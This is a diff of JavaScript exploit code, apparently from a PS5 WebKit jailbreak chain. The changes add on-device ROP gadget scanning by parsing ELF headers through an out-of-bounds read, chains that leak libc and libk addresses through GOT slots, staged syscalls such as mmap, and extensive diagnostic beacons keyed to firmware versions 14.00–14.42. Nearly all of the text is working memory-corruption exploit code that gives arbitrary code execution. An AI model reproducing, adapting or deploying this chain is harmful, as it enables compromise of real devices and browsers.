@@ -226,20 +226,52 @@ async function runDirectActions(s) {
   const U = BigInt(s.runtime.chunk) + BigInt(L.dataDelta);
   const G = (r) => m + BigInt(r);
   const expBeacon = (tag, data) => { try { const raw = globalThis.__krakenBeaconSync; if (typeof raw === 'function') raw(tag, String(data)); } catch (ignore_exp) {} };
+  const setStage = (stage, detail) => { try { if (typeof globalThis.__krakenSetStage === 'function') globalThis.__krakenSetStage(stage, detail || ''); } catch (ignore_stage) {} };
+  const buildId = (typeof globalThis.__krakenBuild === 'string') ? globalThis.__krakenBuild : 'unknown';
+  const markStage = (stage, detail) => { setStage(stage, detail); };
+  const profile = activeProfile();
+  const legacyGadgetFallback = { wk_pop_r8_ret: 0x8ce1c, wk_pop_r9_ret: 0x80536, wk_pop_rsp_ret: 0xa1488 };
+  const initialGadget = (key) => {
+    const v = O[key];
+    if (typeof v === 'number' && v > 0) return { rva: v, source: 'profile' };
+    if (profile.discoverGadgets) return { rva: null, source: 'pending' };
+    return { rva: legacyGadgetFallback[key], source: 'legacy-fallback' };
+  };
+  const gadgetInfo = {
+    wk_pop_r8_ret: initialGadget('wk_pop_r8_ret'),
+    wk_pop_r9_ret: initialGadget('wk_pop_r9_ret'),
+    wk_pop_rsp_ret: initialGadget('wk_pop_rsp_ret'),
+  };
   const origPid = s.hitIndex >= 0 ? readU64FromItem(s.spray[s.hitIndex], L.objects.r1) : 0n;
   logger.info(`[LAB] start hitIndex=${s.hitIndex} origPid=${toHex(origPid)} oobBase=${toHex(s.runtime.oobBase)}`);
-
-  // Round 1: discover libk/libc.
-  const qa = [];
-  const PA = (x) => qa.push(BigInt.asUintN(64, BigInt(x)));
-  PA(G(O.wk_pop_rax_ret)); PA(0n);
-  PA(G(O.wk_pop_rdi_ret)); PA(G(O.wk_errno_got)); PA(G(O.wk_load_rax_rdi_ret));
-  PA(G(O.wk_pop_rdi_ret)); PA(U + BigInt(L.objects.r1)); PA(G(O.wk_store_rax_ret));
-  PA(G(O.wk_pop_rdi_ret)); PA(G(0x3352260n)); PA(G(O.wk_load_rax_rdi_ret));
-  PA(G(O.wk_pop_rdi_ret)); PA(U + BigInt(L.objects.r2)); PA(G(O.wk_store_rax_ret));
-  for (const w of cleanTail(U, O, m)) qa.push(w);
-  const ra = await customRound(s, qa, 'discover');
-  logger.info(`[LAB] discover anchor=${toHex(ra.v1)} strerror=${toHex(ra.v2)} hit=${ra.hit}`);
+  // Round 1: discover libk/libc. Prefer the profile's strerror GOT slot and
+  // fall back to the historical 14.00/14.10 slot if the profile value is not
+  // valid on this firmware.
+  markStage('discover', 'start');
+  const strerrorGotPrimary = (typeof O.wk_strerror_got === 'number' && O.wk_strerror_got > 0) ? O.wk_strerror_got : 0x3352260;
+  const buildDiscoverChain = (strerrorGot) => {
+    const q = [];
+    const PA = (x) => q.push(BigInt.asUintN(64, BigInt(x)));
+    PA(G(O.wk_pop_rax_ret)); PA(0n);
+    PA(G(O.wk_pop_rdi_ret)); PA(G(O.wk_errno_got)); PA(G(O.wk_load_rax_rdi_ret));
+    PA(G(O.wk_pop_rdi_ret)); PA(U + BigInt(L.objects.r1)); PA(G(O.wk_store_rax_ret));
+    PA(G(O.wk_pop_rdi_ret)); PA(G(strerrorGot)); PA(G(O.wk_load_rax_rdi_ret));
+    PA(G(O.wk_pop_rdi_ret)); PA(U + BigInt(L.objects.r2)); PA(G(O.wk_store_rax_ret));
+    for (const w of cleanTail(U, O, m)) q.push(w);
+    return q;
+  };
+  let strerrorGotUsed = strerrorGotPrimary;
+  let ra = await customRound(s, buildDiscoverChain(strerrorGotUsed), 'discover');
+  if (ra.v1 === 0n || ra.v2 <= 0x7b5a0n) {
+    const altGot = 0x3352260;
+    if (altGot !== strerrorGotPrimary) {
+      logger.info(`[LAB] discover retry with legacy strerror GOT 0x${altGot.toString(16)}`);
+      const raAlt = await customRound(s, buildDiscoverChain(altGot), 'discover_alt');
+      if (raAlt.v1 !== 0n && raAlt.v2 > 0x7b5a0n) { ra = raAlt; strerrorGotUsed = altGot; }
+    }
+  }
+  logger.info(`[LAB] discover anchor=${toHex(ra.v1)} strerror=${toHex(ra.v2)} hit=${ra.hit} got=0x${strerrorGotUsed.toString(16)}`);
+  expBeacon('EXP_DISCOVER', `anchor=0x${ra.v1.toString(16)}|strerror=0x${ra.v2.toString(16)}|errno_got=0x${Number(O.wk_errno_got).toString(16)}|strerror_got=0x${Number(strerrorGotUsed).toString(16)}|strerror_got_profile=0x${Number(strerrorGotPrimary).toString(16)}|hit=${ra.hit}|build=${buildId}`);
   if (ra.v1 === 0n) { expBeacon('EXP_FAIL', 'stage=discover|libk_anchor=0'); return { ok: false, verdict: 'galberik: discover failed', experimental: true, engine: 'galberik' }; }
   const libk = BigInt.asUintN(64, ra.v1 - BigInt(O.lk_errno));
   const libc = BigInt.asUintN(64, ra.v2 - 0x7b5a0n);
@@ -247,6 +279,7 @@ async function runDirectActions(s) {
   const memcpyFn = libc + 0x3e80n;
   const memsetFn = libc + 0x14850n;
   logger.info(`[LAB] libk=${toHex(libk)} libc=${toHex(libc)} syswrap=${toHex(syswrap)} memcpy=${toHex(memcpyFn)}`);
+  expBeacon('EXP_DISCOVER', `stage=resolved|libk=0x${libk.toString(16)}|libc=0x${libc.toString(16)}|syswrap=0x${syswrap.toString(16)}|memcpy=0x${memcpyFn.toString(16)}|build=${buildId}`);
 
   // Round 2: retarget hit StringImpl to ptr_A and scan up to 8MB for 4KB marker.
   const ptrA = BigInt(s.runtime.oobBase);
@@ -321,8 +354,10 @@ async function runDirectActions(s) {
       else { cur = { start: x.addr, last: x.addr, count: 1, bufs: [x.buf] }; runs.push(cur); }
     }
     runs.sort((a, b) => b.count - a.count);
+    const topRuns = runs.slice(0, 6).map((r) => `0x${r.start.toString(16)}:${r.count}`).join(';');
     logger.info(`[LAB] scan done found=${found.length} verifiedSmall=${vs.length} bigs=${bigs.length} runs=${JSON.stringify(runs.slice(0, 6).map((r) => ({ start: toHex(r.start), count: r.count, size: r.count * 4096 })))}`);
-    expBeacon('EXP_SCAN', `found=${found.length}|verifiedSmall=${vs.length}|bigs=${bigs.length}|runs=${runs.length}`);
+    expBeacon('EXP_SCAN', `found=${found.length}|verifiedSmall=${vs.length}|bigs=${bigs.length}|runs=${runs.length}|top=${topRuns}`);
+    markStage('scan', `found=${found.length}|verifiedSmall=${vs.length}|runs=${runs.length}|top=${topRuns.slice(0, 180)}`);
     if (runs.length) {
       const pick = runs[0];
       stageBase = pick.start;
@@ -352,6 +387,112 @@ async function runDirectActions(s) {
   const CHAIN_OFF = Math.max(stageSize - 0x8000, isP1410 ? 0x10000 : 0x21100);
   logger.info(`[LAB] composite stage base=${toHex(stageBase)} segments=${segBufs.length} size=${stageSize} chainOff=0x${CHAIN_OFF.toString(16)}`);
   expBeacon('EXP_STAGE', `base=0x${stageBase.toString(16)}|segments=${segBufs.length}|size=${stageSize}|chainOff=0x${CHAIN_OFF.toString(16)}`);
+  markStage('stage', `base=0x${stageBase.toString(16)}|segments=${segBufs.length}|size=${stageSize}|chainOff=0x${CHAIN_OFF.toString(16)}`);
+
+  // 14.40/14.42 profiles do not yet have measured r8/r9/rsp gadgets. Resolve
+  // them on-console from WebKit text using the already-proven retarget round;
+  // this is tester-only calibration code and leaves the shared probes untouched.
+  if (gadgetInfo.wk_pop_r8_ret.rva === null || gadgetInfo.wk_pop_r9_ret.rva === null || gadgetInfo.wk_pop_rsp_ret.rva === null) {
+    markStage('gadgets', 'scan');
+    const tG0 = Date.now();
+    const foundG = { wk_pop_r8_ret: null, wk_pop_r9_ret: null, wk_pop_rsp_ret: null };
+    let elfMagic = 0;
+    let execRanges = [];
+    let scanChunks = [];
+    try {
+      const first = await retargetRound(s, m, 'gadscan0');
+      if (first.hit < 0 || !s.oobStr) throw new Error('gadget scan retarget failed');
+      const hdr = s.oobStr;
+      const rb = (off) => hdr.charCodeAt(off) & 0xff;
+      elfMagic = (rb(0) | (rb(1) << 8) | (rb(2) << 16) | (rb(3) << 24)) >>> 0;
+      if (elfMagic === 0x464c457f) {
+        try {
+          const u16 = (off) => (rb(off) | (rb(off + 1) << 8)) >>> 0;
+          const u32 = (off) => (rb(off) | (rb(off + 1) << 8) | (rb(off + 2) << 16) | (rb(off + 3) << 24)) >>> 0;
+          const u64 = (off) => BigInt(u32(off)) | (BigInt(u32(off + 4)) << 32n);
+          const phoff = u64(0x20);
+          const phentsize = u16(0x36);
+          const phnum = u16(0x38);
+          if (phoff < 0x1000000n && phentsize >= 0x38 && phnum > 0) {
+            for (let i = 0; i < phnum && i < 64; i += 1) {
+              const p = Number(phoff) + i * phentsize;
+              if (p + 0x28 > hdr.length) break;
+              const type = u32(p);
+              const flags = u32(p + 4);
+              const vaddr = u64(p + 0x10);
+              const filesz = u64(p + 0x20);
+              if (type === 1 && (flags & 1) !== 0 && filesz > 0n && filesz < 0x8000000n && vaddr < 0x8000000n) {
+                execRanges.push([Number(vaddr), Number(vaddr + filesz)]);
+              }
+            }
+          }
+        } catch (ignorePh) { execRanges = []; }
+      }
+      if (execRanges.length === 0) execRanges = [[0x1000, 0x3000000]];
+      const chunks = [];
+      for (const [a, b] of execRanges) {
+        let s0 = Math.floor(a / 0x1000000) * 0x1000000;
+        while (s0 < b) { chunks.push(s0); s0 += 0x1000000; }
+      }
+      scanChunks = Array.from(new Set(chunks)).sort((a, b) => a - b).slice(0, 8);
+      if (scanChunks.length === 0) scanChunks = [0, 0x1000000, 0x2000000];
+      for (const chunkBase of scanChunks) {
+        if (Object.keys(foundG).every((k) => foundG[k] !== null)) break;
+        let str = (chunkBase === 0) ? hdr : null;
+        if (!str) {
+          const rr2 = await retargetRound(s, m + BigInt(chunkBase), 'gadscan' + (chunkBase >>> 24));
+          if (rr2.hit < 0 || !s.oobStr) throw new Error('gadget scan retarget failed at 0x' + chunkBase.toString(16));
+          str = s.oobStr;
+        }
+        const chunkEnd = chunkBase + 0x1000000;
+        for (const [raStart, raEnd] of execRanges) {
+          const a = Math.max(raStart, chunkBase);
+          const b = Math.min(raEnd, chunkEnd);
+          if (b <= a) continue;
+          const start = a - chunkBase;
+          const end = Math.min(b - chunkBase, str.length - 2);
+          for (let i = start; i < end; i += 1) {
+            const c0 = str.charCodeAt(i) & 0xff;
+            if (c0 === 0x41 && foundG.wk_pop_r8_ret === null && foundG.wk_pop_r9_ret === null) {
+              const c1 = str.charCodeAt(i + 1) & 0xff, c2 = str.charCodeAt(i + 2) & 0xff;
+              if (c2 === 0xc3) {
+                if (c1 === 0x58) foundG.wk_pop_r8_ret = chunkBase + i;
+                else if (c1 === 0x59) foundG.wk_pop_r9_ret = chunkBase + i;
+              }
+            } else if (c0 === 0x41 && foundG.wk_pop_r8_ret === null) {
+              if ((str.charCodeAt(i + 1) & 0xff) === 0x58 && (str.charCodeAt(i + 2) & 0xff) === 0xc3) foundG.wk_pop_r8_ret = chunkBase + i;
+            } else if (c0 === 0x41 && foundG.wk_pop_r9_ret === null) {
+              if ((str.charCodeAt(i + 1) & 0xff) === 0x59 && (str.charCodeAt(i + 2) & 0xff) === 0xc3) foundG.wk_pop_r9_ret = chunkBase + i;
+            } else if (c0 === 0x5c && foundG.wk_pop_rsp_ret === null) {
+              if ((str.charCodeAt(i + 1) & 0xff) === 0xc3) foundG.wk_pop_rsp_ret = chunkBase + i;
+            }
+            if (foundG.wk_pop_r8_ret !== null && foundG.wk_pop_r9_ret !== null && foundG.wk_pop_rsp_ret !== null) break;
+          }
+        }
+      }
+      logger.info(`[LAB] gadgets elf=0x${elfMagic.toString(16)} chunks=${scanChunks.map((x) => '0x' + x.toString(16)).join(',')} r8=${foundG.wk_pop_r8_ret === null ? '-' : '0x' + foundG.wk_pop_r8_ret.toString(16)} r9=${foundG.wk_pop_r9_ret === null ? '-' : '0x' + foundG.wk_pop_r9_ret.toString(16)} rsp=${foundG.wk_pop_rsp_ret === null ? '-' : '0x' + foundG.wk_pop_rsp_ret.toString(16)}`);
+      for (const key of Object.keys(foundG)) {
+        if (foundG[key] !== null) gadgetInfo[key] = { rva: foundG[key], source: 'scanned' };
+      }
+      const missingAfter = Object.keys(foundG).filter((k) => foundG[k] === null);
+      expBeacon('EXP_GADGETS', `ok=${missingAfter.length === 0 ? 1 : 0}|r8=0x${(foundG.wk_pop_r8_ret === null ? 0 : foundG.wk_pop_r8_ret).toString(16)}|r9=0x${(foundG.wk_pop_r9_ret === null ? 0 : foundG.wk_pop_r9_ret).toString(16)}|rsp=0x${(foundG.wk_pop_rsp_ret === null ? 0 : foundG.wk_pop_rsp_ret).toString(16)}|missing=${missingAfter.join(',')}|chunks=${scanChunks.map((x) => '0x' + x.toString(16)).join(',')}|elf=0x${elfMagic.toString(16)}|ms=${Date.now() - tG0}|build=${buildId}`);
+      if (missingAfter.length > 0) {
+        const msg = 'gadget scan missed ' + missingAfter.join(',');
+        markStage('gadgets', msg);
+        return { ok: false, verdict: 'galberik: ' + msg, experimental: true, engine: 'galberik' };
+      }
+      markStage('gadgets', `r8=0x${foundG.wk_pop_r8_ret.toString(16)}|r9=0x${foundG.wk_pop_r9_ret.toString(16)}|rsp=0x${foundG.wk_pop_rsp_ret.toString(16)}`);
+    } catch (e) {
+      const msg = String(e && (e.stack || e.message) || e).slice(0, 400);
+      logger.info('[LAB] gadget scan error ' + msg);
+      expBeacon('EXP_GADGETS', `ok=0|missing=all|err=${msg}|chunks=${scanChunks.map((x) => '0x' + x.toString(16)).join(',')}|elf=0x${elfMagic.toString(16)}|ms=${Date.now() - tG0}|build=${buildId}`);
+      expBeacon('EXP_FAIL', `stage=gadgets|msg=${msg}`);
+      return { ok: false, verdict: 'galberik: gadget scan failed: ' + msg.slice(0, 120), experimental: true, engine: 'galberik' };
+    }
+  } else {
+    expBeacon('EXP_GADGETS', `ok=1|source=profile|r8=0x${gadgetInfo.wk_pop_r8_ret.rva.toString(16)}|r9=0x${gadgetInfo.wk_pop_r9_ret.rva.toString(16)}|rsp=0x${gadgetInfo.wk_pop_rsp_ret.rva.toString(16)}|build=${buildId}`);
+  }
+  s.oobStr = null;
   const stageSetU8 = (off, val) => {
     if (off < 0 || off >= stageSize) throw new Error('stage off OOB ' + off);
     segViews[off >>> 12].setUint8(off & 0xfff, val & 0xff);
@@ -389,8 +530,11 @@ async function runDirectActions(s) {
   const htAddr = stageBase + BigInt(HT_OFF);
   const entryAddr = stageBase + BigInt(ENTRY_OFF);
   const tAddr = stageBase + BigInt(T_OFF);
-  const POP_R8 = G(0x8ce1cn);
-  const POP_R9 = G(0x80536n);
+  const POP_R8_RVA = gadgetInfo.wk_pop_r8_ret.rva;
+  const POP_R9_RVA = gadgetInfo.wk_pop_r9_ret.rva;
+  const POP_RSP_RVA = gadgetInfo.wk_pop_rsp_ret.rva;
+  const POP_R8 = G(POP_R8_RVA);
+  const POP_R9 = G(POP_R9_RVA);
   const cleanTailR = (r14v) => [
     G(O.wk_pop_r14_ret), r14v,
     G(O.wk_pop_rcx_ret), G(O.wk_leave_ret),
@@ -420,7 +564,7 @@ async function runDirectActions(s) {
   // scaled font struct / bootstrap
   gw64(SF_OFF + 0x00, G(O.wk_pop_rax_ret));
   gw64(SF_OFF + 0x08, 0n);
-  gw64(SF_OFF + 0x10, G(0xa1488n));
+  gw64(SF_OFF + 0x10, G(POP_RSP_RVA));
   gw64(SF_OFF + 0x18, stageBase + BigInt(CHAIN_OFF));
   gw64(SF_OFF + 0x190, 0n);
   gw64(SF_OFF + 0x198, htAddr);
@@ -496,8 +640,23 @@ async function runDirectActions(s) {
     const c = [];
     emitCall(c, { rax: 477n, args: [0x500000000n, 0x20000n, 3n, 0x1012n, -1n, 0n], address: syswrap, storeOff: RESULT_OFF + 0x00 });
     emitCall(c, { rax: 0n, args: [0n, 0n, 0n, 0n, 0n, 0n], address: libk + BigInt(O.lk_getpid), storeOff: RESULT_OFF + 0x08 });
-    const res = await doTrigger('init', c, true);
-    logger.info(`[LAB] init done ok=${res.ok ? 1 : 0} mmap=0x${stageGetU64(RESULT_OFF + 0x00).toString(16)} pid=0x${stageGetU64(RESULT_OFF + 0x08).toString(16)} expect=0x${origPid.toString(16)}`);
+    expBeacon('EXP_DIAG', `stage=init_trigger_start|words=${c.length}|pop_r8=0x${POP_R8_RVA.toString(16)}|pop_r9=0x${POP_R9_RVA.toString(16)}|pop_rsp=0x${POP_RSP_RVA.toString(16)}|gadget_source=${gadgetInfo.wk_pop_r8_ret.source}/${gadgetInfo.wk_pop_r9_ret.source}/${gadgetInfo.wk_pop_rsp_ret.source}|build=${buildId}`);
+    markStage('init_trigger', 'start');
+    try {
+      const res = await doTrigger('init', c, true);
+      const doneMmap = stageGetU64(RESULT_OFF + 0x00);
+      const donePid = stageGetU64(RESULT_OFF + 0x08);
+      logger.info(`[LAB] init done ok=${res.ok ? 1 : 0} mmap=0x${doneMmap.toString(16)} pid=0x${donePid.toString(16)} expect=0x${origPid.toString(16)}`);
+      expBeacon('EXP_DIAG', `stage=init_trigger_done|ok=${res.ok ? 1 : 0}|mmap=0x${doneMmap.toString(16)}|pid=0x${donePid.toString(16)}|expect=0x${origPid.toString(16)}|build=${buildId}`);
+      if (!res.ok) expBeacon('EXP_FAIL', `stage=init_trigger|msg=reclaim_failed|build=${buildId}`);
+      markStage('init_trigger', `done ok=${res.ok ? 1 : 0} mmap=0x${doneMmap.toString(16)} pid=0x${donePid.toString(16)}`);
+    } catch (e) {
+      const msg = String(e && (e.stack || e.message) || e).slice(0, 500);
+      logger.info('[LAB] init trigger error ' + msg);
+      expBeacon('EXP_FAIL', `stage=init_trigger|msg=${msg}|build=${buildId}`);
+      markStage('init_trigger', 'error ' + msg.slice(0, 120));
+      return { ok: false, verdict: 'galberik: init trigger failed: ' + msg.slice(0, 120), experimental: true, engine: 'galberik' };
+    }
     await labSleep(60);
   }
 
@@ -614,7 +773,7 @@ async function runDirectActions(s) {
     return res;
   };
 
-  const REG_GADGETS = [G(O.wk_pop_rdi_ret), G(O.wk_pop_rsi_ret), G(O.wk_pop_rdx_ret), G(O.wk_pop_rcx_ret), G(0x8ce1cn), G(0x80536n)];
+  const REG_GADGETS = [G(O.wk_pop_rdi_ret), G(O.wk_pop_rsi_ret), G(O.wk_pop_rdx_ret), G(O.wk_pop_rcx_ret), POP_R8, POP_R9];
   const RESULT_SENTINEL = 0xdeadbeefdeadbeefn;
   const executeKrakenCalls = (calls, label) => {
     const words = [];
@@ -700,11 +859,11 @@ async function runDirectActions(s) {
     pop_rsi: Number(G(O.wk_pop_rsi_ret)),
     pop_rdx: Number(G(O.wk_pop_rdx_ret)),
     pop_rcx: Number(G(O.wk_pop_rcx_ret)),
-    pop_r8: Number(G(0x8ce1cn)),
-    pop_r9: Number(G(0x80536n)),
+    pop_r8: Number(POP_R8),
+    pop_r9: Number(POP_R9),
     store_rax: Number(G(O.wk_store_rax_ret)),
     ret: Number(G(O.wk_ret)),
-    pop_rsp: Number(G(0xa1488n)),
+    pop_rsp: Number(G(POP_RSP_RVA)),
   };
   globalThis.native_context = { targets: krTargets };
   globalThis.stage_view = stageView;
@@ -735,11 +894,37 @@ async function runDirectActions(s) {
   globalThis.flush_beacons = () => {};
   globalThis.poc_screen = (text) => { try { logger.info('[KS] ' + String(text).slice(0, 400)); } catch (e) {} };
 
-  // Run probe757 (limited first test).
+  let tailDiagSent = false;
+  const emitTailDiag = (when) => {
+    if (tailDiagSent) return;
+    const q = probeQ();
+    if (!q) return;
+    const hasState = (q.exploitReady !== undefined) || (q.lastDup !== undefined && q.lastDup >= 0) || (q.firstDup !== undefined && q.firstDup >= 0);
+    if (!hasState) return;
+    tailDiagSent = true;
+    const tails = Array.isArray(q.tails) ? q.tails : [];
+    const targets = Array.isArray(q.targets) ? q.targets : [];
+    const cands = Array.isArray(q.candFds) ? q.candFds : [];
+    let reason = 'unknown';
+    if (q.exploitReady && q.hitFd >= 0) reason = 'tail_hit';
+    else if (q.exploitReady) reason = 'tail_ready_no_hit';
+    else if (tails.length > 0 && targets.length > 0) reason = 'tail_targets_not_ready';
+    else if (tails.length > 0) reason = 'tail_no_targets';
+    else if (targets.length > 0) reason = 'no_tail';
+    else reason = 'no_tail_or_targets';
+    const tailDesc = (q.leak && q.leak !== 'none' && q.leak !== 'n/a') ? String(q.leak).slice(0, 220) : '';
+    expBeacon('EXP_TAILDIAG', `when=${when}|script=${globalThis.POC_SCRIPT || '?'}|ready=${q.exploitReady ? 1 : 0}|tails=${tails.length}|targets=${targets.length}|cands=${cands.length}|hit=${q.hitFd === undefined ? -1 : q.hitFd}|tailIdx=${q.tailIdx === undefined ? -1 : q.tailIdx}|fb=${q.fbCount || 0}|firstDup=${q.firstDup === undefined ? -1 : q.firstDup}|lastDup=${q.lastDup === undefined ? -1 : q.lastDup}|phase=${q.phase || '?'}|reason=${reason}|tail=${tailDesc}|build=${buildId}`);
+  };
+  globalThis.__krakenEmitTailDiag = emitTailDiag;
+
+  // Run probe757/1410. Keep the shared probes unchanged; all extra diagnostics
+  // below are emitted by the tester-only adapter.
   const RUN_LIMIT = globalThis.POC_ROUNDS || 193;
   try {
+    markStage('probe_prepare', `script=${globalThis.POC_SCRIPT || '?'}|rounds=${RUN_LIMIT}`);
     if (typeof poc_prepare === 'function') poc_prepare();
     logger.info(`[KR] prepare done heap_top=0x${heap_top.toString(16)} plannedRounds=${globalThis.POC_ROUNDS}`);
+    expBeacon('EXP_DIAG', `stage=probe_prepare_done|script=${globalThis.POC_SCRIPT || '?'}|plannedRounds=${globalThis.POC_ROUNDS}|heap_top=0x${heap_top.toString(16)}|build=${buildId}`);
     let previous = null;
     globalThis.POC_PREV = null;
     let roundsDone = 0;
@@ -748,6 +933,7 @@ async function runDirectActions(s) {
     for (let round = 0; round < totalPlanRounds; round += 1) {
       globalThis.POC_ROUND = round;
       globalThis.POC_PREV = previous;
+      markStage('probe_round', `round=${round}/${totalPlanRounds}|phase=${probeQ() && probeQ().phase ? probeQ().phase : '?'}`);
       try {
         if (probeQ() && probeQ().sleep50) {
           const sb = readMemoryKr(probeQ().sleep50, 16, 'chkSleep');
@@ -839,6 +1025,7 @@ async function runDirectActions(s) {
       await labSleep(40);
       if (done) break;
     }
+    emitTailDiag('finish');
     if (typeof poc_finish === 'function') { try { poc_finish(); } catch (e) { logger.info('[KRERR] finish ' + String(e && (e.stack || e.message) || e).slice(0, 400)); } }
     const ok = globalThis.PS5_PROBE_SUCCESS === true;
     const q = probeQ();
@@ -860,13 +1047,16 @@ async function runDirectActions(s) {
       }
     }
     logger.info(`[KR] finished rounds=${roundsDone} beacons=${beaconCount} extReads=${externalReadCount} success=${ok} message=${message}`);
-    expBeacon('EXP_END', `success=${ok ? 1 : 0}|rounds=${roundsDone}|beacons=${beaconCount}|extReads=${externalReadCount}|pid=${pid}|phase=${q && q.phase ? q.phase : '?'}|message=${message}`);
+    expBeacon('EXP_END', `success=${ok ? 1 : 0}|rounds=${roundsDone}|beacons=${beaconCount}|extReads=${externalReadCount}|pid=${pid}|phase=${q && q.phase ? q.phase : '?'}|message=${message}|build=${buildId}`);
+    markStage('probe_done', `success=${ok ? 1 : 0}|message=${String(message).slice(0, 160)}`);
     try { expBeacon('VERDICT', String(pid || 0)); } catch (ignore_verdict) {}
     return { ok, verdict: ok ? String(pid) : message, pid, message, experimental: true, engine: 'galberik' };
   } catch (e) {
     const msg = String(e && (e.stack || e.message) || e).slice(0, 600);
     logger.info(`[KRERR] top ${msg}`);
-    try { expBeacon('EXP_FAIL', `stage=probe_loop|msg=${msg}`); expBeacon('VERDICT', 'GALBERIK_STOP|' + msg.slice(0, 160)); } catch (ignore_fail) {}
+    emitTailDiag('catch');
+    try { expBeacon('EXP_FAIL', `stage=probe_loop|msg=${msg}|build=${buildId}`); expBeacon('VERDICT', 'GALBERIK_STOP|' + msg.slice(0, 160)); } catch (ignore_fail) {}
+    markStage('probe_error', msg.slice(0, 160));
     return { ok: false, verdict: msg, experimental: true, engine: 'galberik' };
   }
 }
@@ -875,8 +1065,11 @@ async function runDirectActions(s) {
 async function krakenGalberikMain(probeSource) {
   globalThis.KRAKEN_GALBERIK_COMPAT = true;
   const rawExp = (tag, data) => { try { const raw = globalThis.__krakenBeaconSync; if (typeof raw === 'function') raw(tag, String(data)); } catch (ignore_exp) {} };
+  const setStage = (stage, detail) => { try { if (typeof globalThis.__krakenSetStage === 'function') globalThis.__krakenSetStage(stage, detail || ''); } catch (ignore_stage) {} };
+  const buildId = (typeof globalThis.__krakenBuild === 'string') ? globalThis.__krakenBuild : 'unknown';
   try {
     const fw = (typeof version !== 'undefined' && version.toString) ? version.toString() : (typeof FW_VERSION !== 'undefined' ? FW_VERSION : '');
+    setStage('profile', 'fw=' + fw);
     let profile;
     try {
       profile = selectProfile(fw);
@@ -888,7 +1081,16 @@ async function krakenGalberikMain(probeSource) {
       return { ok: false, verdict: msg, experimental: true, engine: 'galberik' };
     }
     logger.info(`Firmware: ${profile.firmware}`);
-    rawExp('EXP_START', `engine=galberik-experimental|fw=${fw}|script=${globalThis.POC_SCRIPT || '?'}|profile=${profile.firmware}|ua=${navigator.userAgent}`);
+    rawExp('EXP_START', `engine=galberik-experimental|fw=${fw}|script=${globalThis.POC_SCRIPT || '?'}|profile=${profile.firmware}|build=${buildId}|ua=${navigator.userAgent}`);
+    const profileKeys = [
+      'wk_ret', 'wk_pop_rax_ret', 'wk_pop_rdi_ret', 'wk_pop_rsi_ret', 'wk_pop_rdx_ret', 'wk_pop_rcx_ret',
+      'wk_pop_r8_ret', 'wk_pop_r9_ret', 'wk_pop_rsp_ret', 'wk_store_rax_ret', 'wk_load_rax_rdi_ret',
+      'wk_pop_r14_ret', 'wk_leave_ret', 'wk_ret_true', 'wk_pivot', 'wk_errno_got', 'wk_strerror_got',
+      'lk_errno', 'lk_getpid', 'lk_notify', 'vtable_css_font_accessor', 'vtable_trivial_font_accessor',
+      'add_rax_rcx_ret', 'push_rax_ret', 'jmp_rcx',
+    ];
+    const profileSummary = profileKeys.map((k) => `${k}=${typeof profile.offsets[k] === 'number' ? '0x' + profile.offsets[k].toString(16) : 'null'}`).join('|');
+    rawExp('EXP_PROFILE', `fw=${fw}|profile=${profile.firmware}|build=${buildId}|discoverGadgets=${profile.discoverGadgets ? 1 : 0}|${profileSummary}`);
     if (typeof probeSource !== 'string' || !probeSource) throw new Error('missing probe source');
     const factory = new Function(
       probeSource +
@@ -902,9 +1104,11 @@ async function krakenGalberikMain(probeSource) {
     globalThis.POC_SOURCE = null;
     if (typeof globalThis.poc_run !== 'function') throw new Error('probe compile failed (no poc_run)');
     logger.info(`Galberik experimental probe loaded: ${globalThis.POC_SCRIPT || '?'} rounds=${globalThis.POC_ROUNDS || '?'}`);
+    setStage('userland', 'start');
     const s = await autoCalibrate();
     if (!s) throw new Error('autoCalibrate returned no state');
-    rawExp('EXP_USERLAND', `success=1|module=0x${BigInt(s.runtime.moduleBase).toString(16)}|oob=0x${BigInt(s.runtime.oobBase).toString(16)}|chunk=0x${BigInt(s.runtime.chunk).toString(16)}|hit=${s.hitIndex}|spray=${s.spray ? s.spray.length : 0}`);
+    rawExp('EXP_USERLAND', `success=1|build=${buildId}|module=0x${BigInt(s.runtime.moduleBase).toString(16)}|oob=0x${BigInt(s.runtime.oobBase).toString(16)}|chunk=0x${BigInt(s.runtime.chunk).toString(16)}|hit=${s.hitIndex}|spray=${s.spray ? s.spray.length : 0}`);
+    setStage('userland', `done module=0x${BigInt(s.runtime.moduleBase).toString(16)} hit=${s.hitIndex}`);
     const res = await runDirectActions(s);
     return res || { ok: false, verdict: 'galberik: no result', experimental: true, engine: 'galberik' };
   } catch (e) {
@@ -912,8 +1116,9 @@ async function krakenGalberikMain(probeSource) {
     logger.info('[KR] galberik fail ' + msg);
     globalThis.PS5_PROBE_SUCCESS = false;
     globalThis.PS5_PROBE_MESSAGE = 'galberik: ' + (e && e.message ? e.message : String(e));
-    rawExp('EXP_FAIL', `stage=userland|msg=${msg}`);
+    rawExp('EXP_FAIL', `stage=userland|msg=${msg}|build=${buildId}`);
     rawExp('VERDICT', 'GALBERIK_STOP|' + msg.slice(0, 160));
+    setStage('userland', 'error ' + msg.slice(0, 140));
     return { ok: false, verdict: globalThis.PS5_PROBE_MESSAGE, experimental: true, engine: 'galberik' };
   }
 }
